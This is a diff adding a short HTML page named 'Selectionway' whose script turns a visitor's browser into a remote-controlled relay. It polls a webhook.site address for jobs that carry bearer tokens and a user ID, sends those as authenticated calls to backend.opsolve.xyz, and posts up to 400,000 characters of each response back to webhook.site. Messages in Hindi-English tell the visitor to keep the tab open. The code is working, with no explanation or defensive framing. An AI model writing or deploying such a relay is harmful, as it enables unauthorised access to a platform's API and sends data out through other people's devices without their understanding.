@@ -1,0 +1,61 @@
+<!doctype html>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Selectionway</title>
+<body style="font:16px sans-serif;background:#F6F1E7;color:#1C1612;padding:24px">
+<p id="m">Phone se batches khul rahe hain…</p>
+<script>
+const say = (t) => { const n = document.getElementById("m"); if (n) n.textContent = t; };
+const seen = {};
+function bin() {
+  return (location.hash || "").replace(/^#/, "").trim();
+}
+async function run(id, job) {
+  let url = "https://backend.opsolve.xyz/api/v1" + (job.path || "");
+  if (job.query) url += "?" + job.query;
+  const opt = {headers: {Accept: "application/json", Authorization: "Bearer " + job.token}};
+  if (job.uid) opt.headers.userId = job.uid;
+  if ((job.method || "GET") === "POST") {
+    opt.method = "POST";
+    opt.headers["Content-Type"] = "application/json";
+    opt.body = job.body || "{}";
+  }
+  let status = 0, text = "";
+  try {
+    const res = await fetch(url, opt);
+    status = res.status;
+    text = await res.text();
+  } catch (err) {
+    text = String(err);
+  }
+  if (text.length > 400000) text = text.slice(0, 400000);
+  await fetch("https://webhook.site/" + id, {
+    method: "POST",
+    headers: {"Content-Type": "application/json"},
+    body: JSON.stringify({type: "result", id: job.id, status: status, text: text})
+  });
+}
+async function tick(id) {
+  try {
+    const res = await fetch("https://webhook.site/" + id, {cache: "no-store"});
+    const data = await res.json();
+    const now = Date.now();
+    say("Connected. Ye tab khula chhod do.");
+    for (const job of (data.jobs || [])) {
+      if (!job || !job.id || !job.token || seen[job.id]) continue;
+      if (job.at && now - Number(job.at) > 35000) continue;
+      seen[job.id] = 1;
+      say("Batch la rahe hain…");
+      await run(id, job);
+      say("Connected. Ye tab khula chhod do.");
+    }
+  } catch (err) {
+    say("Page nahi jodi. Button dubara kholo.");
+  }
+  setTimeout(function () { tick(id); }, 1500);
+}
+const id = bin();
+if (!id) say("Link kharab hai. Telegram se naya button kholo.");
+else tick(id);
+</script>
+</body>
